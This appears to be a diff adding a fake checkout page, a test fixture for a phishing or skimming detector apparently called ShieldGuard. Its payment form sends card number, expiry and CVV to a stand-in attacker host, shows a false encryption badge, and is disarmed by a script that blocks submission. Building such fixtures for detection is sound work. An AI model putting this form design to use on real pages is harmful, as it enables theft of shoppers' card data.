@@ -1,0 +1,170 @@
+<!DOCTYPE html>
+<html lang="en">
+  <head>
+    <meta charset="UTF-8" />
+    <title>Complete Your Payment — Secure Checkout</title>
+    <style>
+      * {
+        margin: 0;
+        padding: 0;
+        box-sizing: border-box;
+      }
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", sans-serif;
+        background: #f0f2f5;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        min-height: 100vh;
+      }
+      .checkout {
+        background: white;
+        border-radius: 12px;
+        padding: 32px;
+        width: 420px;
+        box-shadow: 0 4px 24px rgba(0, 0, 0, 0.1);
+      }
+      h2 {
+        font-size: 20px;
+        margin-bottom: 4px;
+        color: #1a1a1a;
+      }
+      .amount {
+        font-size: 28px;
+        font-weight: 700;
+        color: #16a34a;
+        margin-bottom: 20px;
+      }
+      label {
+        display: block;
+        font-size: 13px;
+        font-weight: 600;
+        color: #555;
+        margin-bottom: 4px;
+        margin-top: 12px;
+      }
+      input {
+        width: 100%;
+        padding: 10px 14px;
+        border: 1px solid #ddd;
+        border-radius: 6px;
+        font-size: 14px;
+      }
+      input:focus {
+        outline: none;
+        border-color: #3b82f6;
+      }
+      .row {
+        display: flex;
+        gap: 12px;
+      }
+      .row > div {
+        flex: 1;
+      }
+      button {
+        width: 100%;
+        padding: 14px;
+        background: #16a34a;
+        color: white;
+        border: none;
+        border-radius: 8px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        margin-top: 20px;
+      }
+      button:hover {
+        background: #15803d;
+      }
+      .secure-badge {
+        display: flex;
+        align-items: center;
+        gap: 6px;
+        font-size: 12px;
+        color: #888;
+        margin-top: 12px;
+        justify-content: center;
+      }
+      .order-summary {
+        background: #f9fafb;
+        border-radius: 8px;
+        padding: 16px;
+        margin-bottom: 20px;
+      }
+      .order-summary .item {
+        display: flex;
+        justify-content: space-between;
+        font-size: 14px;
+        margin-bottom: 4px;
+      }
+    </style>
+  </head>
+  <body>
+    <div class="checkout">
+      <h2>Checkout</h2>
+      <div class="amount">$299.99</div>
+
+      <div class="order-summary">
+        <div class="item">
+          <span>Premium Subscription (1yr)</span><span>$249.99</span>
+        </div>
+        <div class="item"><span>Tax</span><span>$25.00</span></div>
+        <div class="item"><span>Processing Fee</span><span>$25.00</span></div>
+      </div>
+
+      <!-- Form submits to an external domain — this is the red flag -->
+      <form
+        action="https://evil-collector.example.com/steal-card"
+        method="POST"
+      >
+        <label>Cardholder Name</label>
+        <input type="text" name="cardholder" placeholder="John Doe" />
+
+        <label>Card Number</label>
+        <input
+          type="text"
+          name="cardnumber"
+          autocomplete="cc-number"
+          placeholder="4242 4242 4242 4242"
+          maxlength="19"
+        />
+
+        <div class="row">
+          <div>
+            <label>Expiry</label>
+            <input
+              type="text"
+              name="expiry"
+              autocomplete="cc-exp"
+              placeholder="MM/YY"
+              maxlength="5"
+            />
+          </div>
+          <div>
+            <label>CVV</label>
+            <input
+              type="text"
+              name="cvv"
+              autocomplete="cc-csc"
+              placeholder="123"
+              maxlength="4"
+            />
+          </div>
+        </div>
+
+        <button type="submit">Pay $299.99</button>
+      </form>
+
+      <div class="secure-badge">🔒 Secured by 256-bit encryption</div>
+    </div>
+
+    <script>
+      document.querySelector("form").addEventListener("submit", function (e) {
+        e.preventDefault();
+        alert(
+          "TEST PAGE — Form submission blocked. This is a fake page for testing ShieldGuard."
+        );
+      });
+    </script>
+  </body>
+</html>
